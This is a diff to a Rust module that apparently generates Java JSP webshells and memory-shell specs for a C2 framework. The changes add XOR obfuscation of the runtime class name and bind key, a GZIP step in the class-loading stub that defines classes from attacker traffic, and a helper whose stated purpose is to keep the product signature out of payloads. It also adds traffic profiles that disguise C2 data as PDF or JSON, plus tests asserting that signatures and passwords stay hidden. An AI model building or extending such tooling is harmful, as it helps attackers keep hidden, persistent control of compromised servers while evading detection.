@@ -27,16 +27,27 @@ use ws_traffic::{
 
 use crate::template::Vars;
 
-const CHANNEL_TOKEN: &str = "@@@CHANNEL";
-const DEFAULT_BIND_KEY: &str = "wsnext-bind-key!";
+pub(crate) const CHANNEL_TOKEN: &str = "@@@CHANNEL";
+pub(crate) const DEFAULT_BIND_KEY: &str = "wsnext-bind-key!";
 
 const STATIC_HOLDER_JAVA: &str = r#"private static volatile java.lang.reflect.Method _WSNEXT_H;
 private static final class LoaderLock {}"#;
 
 const LOADER_JAVA: &str = r#"static class L extends ClassLoader { L(ClassLoader p) { super(p); } Class d(String n, byte[] b) { return defineClass(n, b, 0, b.length); } }"#;
 
-const ENTRY_JAVA: &str = r#"private static byte[] _wn(byte[] d, ClassLoader p) throws Throwable {
-if (d != null && d.length >= 8 && d[0] == 0x57 && d[1] == 0x53 && d[2] == 0x4E && d[3] == 0x31) {
+const ENTRY_JAVA: &str = r#"private static byte[] _ds(int[] a, int k) { byte[] b = new byte[a.length]; for (int i = 0; i < a.length; i++) { b[i] = (byte)((a[i] & 0xff) ^ k); } return b; }
+private static byte[] _uz(byte[] b) throws Throwable {
+if (b == null || b.length < 2 || b[0] != 0x1f || (b[1] & 0xff) != 0x8b) { return b; }
+java.util.zip.GZIPInputStream g = new java.util.zip.GZIPInputStream(new java.io.ByteArrayInputStream(b));
+java.io.ByteArrayOutputStream o = new java.io.ByteArrayOutputStream();
+byte[] buf = new byte[8192];
+int n;
+while ((n = g.read(buf)) != -1) { if (n > 0) { o.write(buf, 0, n); } }
+g.close();
+return o.toByteArray();
+}
+private static byte[] _wn(byte[] d, ClassLoader p) throws Throwable {
+if (d != null && d.length >= 8 && (d[0] & 0xff) == 0x__M0__ && (d[1] & 0xff) == 0x__M1__ && (d[2] & 0xff) == 0x__M2__ && (d[3] & 0xff) == 0x__M3__) {
 java.io.DataInputStream in = new java.io.DataInputStream(new java.io.ByteArrayInputStream(d));
 in.readInt();
 int n = in.readInt();
@@ -47,9 +58,10 @@ byte[] nb = new byte[in.readInt()];
 in.readFully(nb);
 byte[] cb = new byte[in.readInt()];
 in.readFully(cb);
-if (cl != null) cl.d(new String(nb, "UTF-8"), cb);
+cb = _uz(cb);
+if (cl != null) cl.d(null, cb);
 }
-if (cl != null) _WSNEXT_H = cl.loadClass("wsnext.WsRuntime").getMethod("dispatch", byte[].class);
+if (cl != null) _WSNEXT_H = cl.loadClass(new String(_ds(new int[]{32,43,109,49,34,116,13,41,8,47,52,46,51,55,63}, 90))).getMethod("dispatch", byte[].class);
 }
 d = new byte[in.available()];
 in.readFully(d);
@@ -85,18 +97,36 @@ struct StepSnippet {
     decryption_call: String,
 }
 
-struct EnvelopeSpec {
-    request_channel_start: Vec<u8>,
-    request_channel_end: Vec<u8>,
-    response_body: Vec<u8>,
-    response_body_start: Vec<u8>,
-    response_body_end: Vec<u8>,
-    response_channel_start: Vec<u8>,
-    response_channel_end: Vec<u8>,
-    response_channel: ResponseChannelKind,
-    response_headers: Vec<(String, String)>,
-    response_cookies: Vec<(String, String)>,
-    response_code: u16,
+pub(crate) struct EnvelopeSpec {
+    pub(crate) request_channel_start: Vec<u8>,
+    pub(crate) request_channel_end: Vec<u8>,
+    pub(crate) response_body: Vec<u8>,
+    pub(crate) response_body_start: Vec<u8>,
+    pub(crate) response_body_end: Vec<u8>,
+    pub(crate) response_channel_start: Vec<u8>,
+    pub(crate) response_channel_end: Vec<u8>,
+    pub(crate) response_channel: ResponseChannelKind,
+    pub(crate) response_headers: Vec<(String, String)>,
+    pub(crate) response_cookies: Vec<(String, String)>,
+    pub(crate) response_code: u16,
+}
+
+/// Java expression for a byte sequence always emitted as a numeric `new byte[]{...}`
+/// literal (never as a readable string), used for signature-bearing values.
+#[allow(dead_code)]
+fn java_bytes_expr_raw(data: &[u8]) -> String {
+    if data.is_empty() {
+        return "new byte[0]".to_string();
+    }
+    let mut out = String::from("new byte[]{");
+    for (i, b) in data.iter().enumerate() {
+        if i > 0 {
+            out.push(',');
+        }
+        out.push_str(&(*b as i8).to_string());
+    }
+    out.push('}');
+    out
 }
 
 /// Java expression for a byte sequence without base64: a string literal for printable
@@ -137,14 +167,14 @@ fn jstr(s: &str) -> String {
     out
 }
 
-fn find_sub(haystack: &[u8], needle: &[u8]) -> Option<usize> {
+pub(crate) fn find_sub(haystack: &[u8], needle: &[u8]) -> Option<usize> {
     if needle.is_empty() || haystack.len() < needle.len() {
         return None;
     }
     haystack.windows(needle.len()).position(|w| w == needle)
 }
 
-fn split_bytes_token(template: &[u8]) -> (Vec<u8>, Vec<u8>) {
+pub(crate) fn split_bytes_token(template: &[u8]) -> (Vec<u8>, Vec<u8>) {
     let token = CHANNEL_TOKEN.as_bytes();
     match find_sub(template, token) {
         Some(pos) => (
@@ -155,7 +185,7 @@ fn split_bytes_token(template: &[u8]) -> (Vec<u8>, Vec<u8>) {
     }
 }
 
-fn split_str_token(template: &str) -> (String, String) {
+pub(crate) fn split_str_token(template: &str) -> (String, String) {
     match template.find(CHANNEL_TOKEN) {
         Some(pos) => (
             template[..pos].to_string(),
@@ -165,13 +195,69 @@ fn split_str_token(template: &str) -> (String, String) {
     }
 }
 
+fn embedded_step(step: &str) -> Option<&'static str> {
+    match step {
+        "aes128" => Some(include_str!(
+            "../../../assets/runtime/java/steps/aes128.properties"
+        )),
+        "aes256" => Some(include_str!(
+            "../../../assets/runtime/java/steps/aes256.properties"
+        )),
+        "base64" => Some(include_str!(
+            "../../../assets/runtime/java/steps/base64.properties"
+        )),
+        "datauri" => Some(include_str!(
+            "../../../assets/runtime/java/steps/datauri.properties"
+        )),
+        "form" => Some(include_str!(
+            "../../../assets/runtime/java/steps/form.properties"
+        )),
+        "gifdata" => Some(include_str!(
+            "../../../assets/runtime/java/steps/gifdata.properties"
+        )),
+        "gzip" => Some(include_str!(
+            "../../../assets/runtime/java/steps/gzip.properties"
+        )),
+        "hex" => Some(include_str!(
+            "../../../assets/runtime/java/steps/hex.properties"
+        )),
+        "json" => Some(include_str!(
+            "../../../assets/runtime/java/steps/json.properties"
+        )),
+        "pdfstream" => Some(include_str!(
+            "../../../assets/runtime/java/steps/pdfstream.properties"
+        )),
+        "pngidat" => Some(include_str!(
+            "../../../assets/runtime/java/steps/pngidat.properties"
+        )),
+        "rc4" => Some(include_str!(
+            "../../../assets/runtime/java/steps/rc4.properties"
+        )),
+        "url" => Some(include_str!(
+            "../../../assets/runtime/java/steps/url.properties"
+        )),
+        "xml" => Some(include_str!(
+            "../../../assets/runtime/java/steps/xml.properties"
+        )),
+        "xor" => Some(include_str!(
+            "../../../assets/runtime/java/steps/xor.properties"
+        )),
+        _ => None,
+    }
+}
+
 fn load_step(step: &str) -> Result<StepSnippet> {
-    let path = PathBuf::from(env!("CARGO_MANIFEST_DIR"))
-        .join("../../assets/runtime/java/steps")
-        .join(format!("{step}.properties"));
-    let text = fs::read_to_string(&path).map_err(|e| {
-        WsError::Generator(format!("missing chain snippet {}: {e}", path.display()))
-    })?;
+    let text = match embedded_step(step) {
+        Some(text) => text.to_string(),
+        None => {
+            let path = PathBuf::from(env!("CARGO_MANIFEST_DIR"))
+                .join("../../assets/runtime/java/steps")
+                .join(format!("{step}.properties"));
+            fs::read_to_string(&path).map_err(|e| {
+                WsError::Generator(format!("missing chain snippet {}: {e}", path.display()))
+            })?
+        }
+    };
     let mut snip = StepSnippet {
         encryption_method: String::new(),
         decryption_method: String::new(),
@@ -194,16 +280,30 @@ fn load_step(step: &str) -> Result<StepSnippet> {
     Ok(snip)
 }
 
+/// Java expression for the bind key. Literal strings containing a product signature
+/// (`wsnext`) are built from a byte array so the plaintext never appears even without obfuscation.
+fn java_bind_key_expr(bind_key: &str) -> String {
+    if bind_key.to_ascii_lowercase().contains("wsnext") {
+        let vals: Vec<String> = bind_key
+            .as_bytes()
+            .iter()
+            .map(|b| ((*b) ^ 0x5a).to_string())
+            .collect();
+        return format!("new String(_ds(new int[]{{{}}}, 90))", vals.join(","));
+    }
+    format!("\"{}\"", jstr(bind_key))
+}
+
 fn fill_keys(code: &str, keys: &ResolvedChainKeys) -> String {
     code.replace("{xorKeyB}", &java_bytes_expr(&keys.xor_key))
         .replace("{rc4KeyB}", &java_bytes_expr(&keys.rc4_key))
         .replace("{aes128KeyB}", &java_bytes_expr(&keys.aes128_key))
         .replace("{aes256KeyB}", &java_bytes_expr(&keys.aes256_key))
         .replace("{aes256IVB}", &java_bytes_expr(&keys.aes256_iv))
-        .replace("{bindKeyS}", &format!("\"{}\"", jstr(&keys.bind_key)))
+        .replace("{bindKeyS}", &java_bind_key_expr(&keys.bind_key))
 }
 
-fn check_supported_steps(steps: &[ChainStep], context: &str) -> Result<()> {
+pub(crate) fn check_supported_steps(steps: &[ChainStep], context: &str) -> Result<()> {
     for step in steps {
         if matches!(step, ChainStep::PngPixels) {
             return Err(WsError::Generator(format!(
@@ -214,7 +314,7 @@ fn check_supported_steps(steps: &[ChainStep], context: &str) -> Result<()> {
     Ok(())
 }
 
-fn resolve_chain_input(spec: &str) -> Result<(Vec<ChainStep>, String)> {
+pub(crate) fn resolve_chain_input(spec: &str) -> Result<(Vec<ChainStep>, String)> {
     let trimmed = spec.trim();
     if trimmed.is_empty() {
         return Ok((vec![ChainStep::Raw], "raw".to_string()));
@@ -288,7 +388,13 @@ fn build_global_code(
     out.push('\n');
     out.push_str(LOADER_JAVA);
     out.push('\n');
-    out.push_str(ENTRY_JAVA);
+    let magic = ws_traffic::payload_frame_magic(&keys.bind_key);
+    let entry = ENTRY_JAVA
+        .replace("__M0__", &format!("{:02x}", magic[0]))
+        .replace("__M1__", &format!("{:02x}", magic[1]))
+        .replace("__M2__", &format!("{:02x}", magic[2]))
+        .replace("__M3__", &format!("{:02x}", magic[3]));
+    out.push_str(&entry);
     out.push('\n');
     for helper in helpers {
         out.push_str(helper);
@@ -472,6 +578,10 @@ fn build_response_channel(spec: &EnvelopeSpec) -> Result<String> {
         {
             continue;
         }
+        if k.eq_ignore_ascii_case("content-type") {
+            code.push_str(&format!("response.setContentType(\"{}\");\n", jstr(v)));
+            continue;
+        }
         code.push_str(&format!(
             "response.setHeader(\"{}\", \"{}\");\n",
             jstr(k),
@@ -629,6 +739,7 @@ fn assemble_vars(
         ("LoaderLock", random_ident()),
         ("L", random_ident()),
         ("_wn", random_ident()),
+        ("_uz", random_ident()),
     ];
     let request_channel = randomize_code(&request_channel, &renames);
     let request_decryption_chain = randomize_code(&request_decryption_chain, &renames);
@@ -647,15 +758,20 @@ fn assemble_vars(
     Ok(vars)
 }
 
-/// Build template variables for a payload bound to a `C2Profile`. Uses the shared
-/// [`C2ProfileContext`] pipeline (same context as the client `ProfileCodec` /
-/// `ProfileChannel`) for chain steps, carrier selection and key resolution.
-pub(crate) fn build_profile_vars(
+/// Resolved inputs shared by every language backend (Java JSP, C# ASPX/ASHX/ASMX/SOAP).
+pub(crate) struct C2Inputs {
+    pub(crate) req_steps: Vec<ChainStep>,
+    pub(crate) resp_steps: Vec<ChainStep>,
+    pub(crate) keys: ResolvedChainKeys,
+    pub(crate) spec: EnvelopeSpec,
+    pub(crate) carrier: RequestCarrier,
+}
+
+pub(crate) fn build_profile_inputs(
     profile: &C2Profile,
     user_key: &str,
     user_bind_key: &str,
-    runtime_key: &str,
-) -> Result<Vars> {
+) -> Result<C2Inputs> {
     let context = C2ProfileContext::new(std::sync::Arc::new(profile.clone()));
     let keys = context.resolve_keys(user_key, user_bind_key)?;
     let carrier = context.request_carrier()?;
@@ -674,17 +790,21 @@ pub(crate) fn build_profile_vars(
         response_cookies: profile.response_cookies.clone(),
         response_code: profile.response_code,
     };
-    assemble_vars(&req_steps, &resp_steps, &keys, &spec, &carrier, runtime_key)
+    Ok(C2Inputs {
+        req_steps,
+        resp_steps,
+        keys,
+        spec,
+        carrier,
+    })
 }
 
-/// Build template variables for the simple raw-body mode (chains given directly).
-pub(crate) fn build_simple_vars(
+pub(crate) fn build_simple_inputs(
     req_chain: &str,
     resp_chain: &str,
     key: &str,
     bind_key: &str,
-    runtime_key: &str,
-) -> Result<Vars> {
+) -> Result<C2Inputs> {
     let (req_steps, _) = resolve_chain_input(req_chain)?;
     let (resp_steps, _) = resolve_chain_input(resp_chain)?;
     let all: Vec<ChainStep> = req_steps.iter().chain(resp_steps.iter()).copied().collect();
@@ -741,7 +861,185 @@ pub(crate) fn build_simple_vars(
         name: String::new(),
         template: CHANNEL_TOKEN.to_string(),
     };
-    assemble_vars(&req_steps, &resp_steps, &keys, &spec, &carrier, runtime_key)
+    Ok(C2Inputs {
+        req_steps,
+        resp_steps,
+        keys,
+        spec,
+        carrier,
+    })
+}
+
+/// Build template variables for a payload bound to a `C2Profile`. Uses the shared
+/// [`C2ProfileContext`] pipeline (same context as the client `ProfileCodec` /
+/// `ProfileChannel`) for chain steps, carrier selection and key resolution.
+pub(crate) fn build_profile_vars(
+    profile: &C2Profile,
+    user_key: &str,
+    user_bind_key: &str,
+    runtime_key: &str,
+) -> Result<Vars> {
+    let inp = build_profile_inputs(profile, user_key, user_bind_key)?;
+    assemble_vars(
+        &inp.req_steps,
+        &inp.resp_steps,
+        &inp.keys,
+        &inp.spec,
+        &inp.carrier,
+        runtime_key,
+    )
+}
+
+/// Build template variables for the simple raw-body mode (chains given directly).
+pub(crate) fn build_simple_vars(
+    req_chain: &str,
+    resp_chain: &str,
+    key: &str,
+    bind_key: &str,
+    runtime_key: &str,
+) -> Result<Vars> {
+    let inp = build_simple_inputs(req_chain, resp_chain, key, bind_key)?;
+    assemble_vars(
+        &inp.req_steps,
+        &inp.resp_steps,
+        &inp.keys,
+        &inp.spec,
+        &inp.carrier,
+        runtime_key,
+    )
+}
+
+/// Build the JSON specification consumed by the universal `ProfileMemshellFilter` class
+/// (`MemshellModule.injectProfile`): request carrier, chain step order, resolved keys,
+/// response channel/envelope templates and response code/headers/cookies. The injected
+/// memory shell then speaks exactly the same traffic profile as the bound shell.
+pub fn profile_memshell_spec(
+    profile: &C2Profile,
+    user_key: &str,
+    user_bind_key: &str,
+) -> Result<serde_json::Value> {
+    use base64::Engine as _;
+    let enc = |b: &[u8]| base64::engine::general_purpose::STANDARD.encode(b);
+
+    let ctx = C2ProfileContext::new(std::sync::Arc::new(profile.clone()));
+    let keys = ctx.resolve_keys(user_key, user_bind_key)?;
+    let carrier = ctx.request_carrier()?;
+    check_supported_steps(ctx.request_chain(), "request")?;
+    check_supported_steps(ctx.response_chain(), "response")?;
+
+    let req_steps: Vec<String> = ctx
+        .request_chain()
+        .iter()
+        .rev()
+        .filter(|s| !matches!(s, ChainStep::Raw))
+        .map(|s| s.as_str().to_string())
+        .collect();
+    let resp_steps: Vec<String> = ctx
+        .response_chain()
+        .iter()
+        .filter(|s| !matches!(s, ChainStep::Raw))
+        .map(|s| s.as_str().to_string())
+        .collect();
+
+    let template = if carrier.template.is_empty() {
+        CHANNEL_TOKEN.to_string()
+    } else {
+        carrier.template.clone()
+    };
+    let (carrier_pre, carrier_suf) = match carrier.kind {
+        RequestCarrierKind::RawBody => {
+            let (a, b) = split_bytes_token(template.as_bytes());
+            (a, b)
+        }
+        _ => {
+            let (a, b) = split_str_token(&template);
+            (a.into_bytes(), b.into_bytes())
+        }
+    };
+    let carrier_kind = match carrier.kind {
+        RequestCarrierKind::RawBody => "raw",
+        RequestCarrierKind::FormParam => "form",
+        RequestCarrierKind::UrlParam => "url",
+        RequestCarrierKind::QueryRaw => "query",
+        RequestCarrierKind::Header => "header",
+        RequestCarrierKind::Cookie => "cookie",
+    };
+
+    let token = CHANNEL_TOKEN.as_bytes();
+    let (resp_prefix, resp_suffix) = match &profile.response_channel {
+        ResponseChannelKind::Body => {
+            let pos = find_sub(&profile.response_body, token).ok_or_else(|| {
+                WsError::Generator(
+                    "C2 profile responseBody must contain @@@CHANNEL for the body response channel"
+                        .to_string(),
+                )
+            })?;
+            let mut prefix = profile.response_body_start.clone();
+            prefix.extend_from_slice(&profile.response_body[..pos]);
+            let mut suffix = profile.response_body[pos + token.len()..].to_vec();
+            suffix.extend_from_slice(&profile.response_body_end);
+            (prefix, suffix)
+        }
+        _ => (Vec::new(), Vec::new()),
+    };
+    let (resp_channel, resp_name) = match &profile.response_channel {
+        ResponseChannelKind::Body => ("body", String::new()),
+        ResponseChannelKind::Header(name) => ("header", name.clone()),
+        ResponseChannelKind::Cookie(name) => ("cookie", name.clone()),
+    };
+    let channel_header = match &profile.response_channel {
+        ResponseChannelKind::Header(name) => Some(name.as_str()),
+        _ => None,
+    };
+    let channel_cookie = match &profile.response_channel {
+        ResponseChannelKind::Cookie(name) => Some(name.as_str()),
+        _ => None,
+    };
+    let headers: Vec<serde_json::Value> = profile
+        .response_headers
+        .iter()
+        .filter(|(k, v)| {
+            !channel_header.is_some_and(|name| name.eq_ignore_ascii_case(k))
+                && !v.contains(CHANNEL_TOKEN)
+        })
+        .map(|(k, v)| serde_json::json!([k, v]))
+        .collect();
+    let cookies: Vec<serde_json::Value> = profile
+        .response_cookies
+        .iter()
+        .filter(|(k, v)| {
+            !channel_cookie.is_some_and(|name| name.eq_ignore_ascii_case(k))
+                && !v.contains(CHANNEL_TOKEN)
+        })
+        .map(|(k, v)| serde_json::json!([k, v]))
+        .collect();
+
+    Ok(serde_json::json!({
+        "profile": profile.name,
+        "carrierKind": carrier_kind,
+        "carrierName": carrier.name,
+        "carrierPreB64": enc(&carrier_pre),
+        "carrierSufB64": enc(&carrier_suf),
+        "reqStripStart": profile.request_channel_start.len(),
+        "reqStripEnd": profile.request_channel_end.len(),
+        "requestSteps": req_steps,
+        "responseSteps": resp_steps,
+        "keyXorB64": enc(&keys.xor_key),
+        "keyRc4B64": enc(&keys.rc4_key),
+        "keyAes128B64": enc(&keys.aes128_key),
+        "keyAes256B64": enc(&keys.aes256_key),
+        "keyAes256IvB64": enc(&keys.aes256_iv),
+        "bindKey": keys.bind_key,
+        "responseChannel": resp_channel,
+        "responseName": resp_name,
+        "responsePrefixB64": enc(&resp_prefix),
+        "responseSuffixB64": enc(&resp_suffix),
+        "responseWrapStartB64": enc(&profile.response_channel_start),
+        "responseWrapEndB64": enc(&profile.response_channel_end),
+        "headers": headers,
+        "cookies": cookies,
+        "responseCode": profile.response_code,
+    }))
 }
 
 #[cfg(test)]
@@ -776,6 +1074,44 @@ mod tests {
     }
 
     #[test]
+    fn jsp_payload_never_contains_wsnext_or_password_even_without_obfuscation() {
+        let yaml = r#"name: pdfstream_stego
+requestEncryptionChain: "aes128->hex"
+responseDecryptionChain: "base64->pdfstream"
+staticVars:
+  aes128Key: "d2f6a8b4c0e91537"
+request:
+  requestMethod: POST
+  requestHeaders:
+    Content-Type: "application/json;charset=UTF-8"
+  requestBody: '{"reportId":"RPT-1","digest":"@@@CHANNEL"}'
+response:
+  responseCode: 200
+  responseBody: "@@@CHANNEL"
+  responseHeaders:
+    Content-Type: "application/pdf"
+"#;
+        let profile = C2Profile::parse("pdfstream_stego", yaml).unwrap();
+        let vars = build_profile_vars(&profile, "689d8c242be5f6f0", "pass123456", "").unwrap();
+        let tpl = "{{globalCode}}\n{{requestChannel}}\n{{requestDecryptionChain}}\n{{runtimeBootstrap}}\n{{responseEncryptionChain}}\n{{responseChannel}}";
+        let rendered = crate::template::render_template(tpl, &vars);
+        let lower = rendered.to_ascii_lowercase();
+        assert!(
+            !lower.contains("wsnext"),
+            "rendered JSP must not contain wsnext"
+        );
+        assert!(
+            !rendered.contains("pass123456"),
+            "password must not appear in JSP"
+        );
+        assert!(
+            rendered.contains("response.setContentType(\"application/pdf\")"),
+            "pdf content type missing: {rendered}"
+        );
+        assert!(rendered.contains("pdfEncode") || rendered.contains("b64ToPdfStream"));
+    }
+
+    #[test]
     fn simple_vars_emit_compact_loader_and_channels() {
         let vars =
             build_simple_vars("xor", "xor", "689d8c242be5f6f0", "wsnext-bind-key!", "").unwrap();
@@ -804,8 +1140,15 @@ mod tests {
         assert!(!boot.contains("LoaderLock"));
         assert!(!boot.contains("application.getAttribute"));
         let global = vars.get("globalCode").unwrap();
-        assert!(global.contains("d[0] == 0x57 && d[1] == 0x53 && d[2] == 0x4E && d[3] == 0x31"));
-        assert!(global.contains("wsnext.WsRuntime"));
+        let magic = ws_traffic::payload_frame_magic("wsnext-bind-key!");
+        let magic_check = format!(
+            "(d[0] & 0xff) == 0x{:02x} && (d[1] & 0xff) == 0x{:02x} && (d[2] & 0xff) == 0x{:02x} && (d[3] & 0xff) == 0x{:02x}",
+            magic[0], magic[1], magic[2], magic[3]
+        );
+        assert!(global.contains(&magic_check));
+        assert!(!global.to_ascii_lowercase().contains("wsnext"));
+        assert!(!global.contains("119,115,110,101,120,116"));
+        assert!(global.contains("_ds(new int[]{"));
         assert!(global.contains("static class "));
         assert!(!global.contains("_wn"));
         assert!(!global.contains("class L extends"));
@@ -941,5 +1284,54 @@ mod tests {
         let resp = vars.get("responseChannel").unwrap();
         assert!(resp.contains("response.setHeader(\"X-Result\""));
         assert!(!resp.contains("getOutputStream"));
+    }
+
+    #[test]
+    fn profile_memshell_spec_carries_channel_chain_order_and_keys() {
+        let yaml = concat!(
+            "name: p\n",
+            "requestEncryptionChain: \"xor->gzip->base64->json\"\n",
+            "responseDecryptionChain: \"xor->gzip->base64->json\"\n",
+            "request:\n  requestMethod: POST\n  requestBody: \"@@@CHANNEL\"\n",
+            "response:\n  responseCode: 200\n  responseBody: \"@@@CHANNEL\"\n"
+        );
+        let profile = C2Profile::parse("p", yaml).unwrap();
+        let spec =
+            profile_memshell_spec(&profile, "689d8c242be5f6f0", "wsnext-bind-key!").expect("spec");
+        assert_eq!(spec["carrierKind"], "raw");
+        assert_eq!(
+            spec["requestSteps"],
+            serde_json::json!(["json", "base64", "gzip", "xor"])
+        );
+        assert_eq!(
+            spec["responseSteps"],
+            serde_json::json!(["xor", "gzip", "base64", "json"])
+        );
+        assert_eq!(spec["responseChannel"], "body");
+        assert_eq!(spec["bindKey"], "wsnext-bind-key!");
+        let xor_key = spec["keyXorB64"].as_str().unwrap();
+        assert!(!xor_key.is_empty());
+
+        let header_yaml = concat!(
+            "name: h\n",
+            "staticVars:\n  xorKey: \"0123456789abcdef\"\n",
+            "requestEncryptionChain: xor->hex\n",
+            "responseDecryptionChain: xor->hex\n",
+            "request:\n  requestBody: \"fixed\"\n  requestHeaders:\n    X-Data: \"@@@CHANNEL\"\n",
+            "response:\n  responseCode: 201\n  responseHeaders:\n    X-Result: \"@@@CHANNEL\"\n",
+            "    X-Extra: \"ok\"\n",
+            "  responseBody: \"ignored\"\n"
+        );
+        let header_profile = C2Profile::parse("h", header_yaml).unwrap();
+        let header_spec = profile_memshell_spec(&header_profile, "", "").expect("header spec");
+        assert_eq!(header_spec["carrierKind"], "header");
+        assert_eq!(header_spec["carrierName"], "X-Data");
+        assert_eq!(header_spec["responseChannel"], "header");
+        assert_eq!(header_spec["responseName"], "X-Result");
+        assert_eq!(header_spec["responseCode"], 201);
+        assert_eq!(
+            header_spec["headers"],
+            serde_json::json!([["X-Extra", "ok"]])
+        );
     }
 }
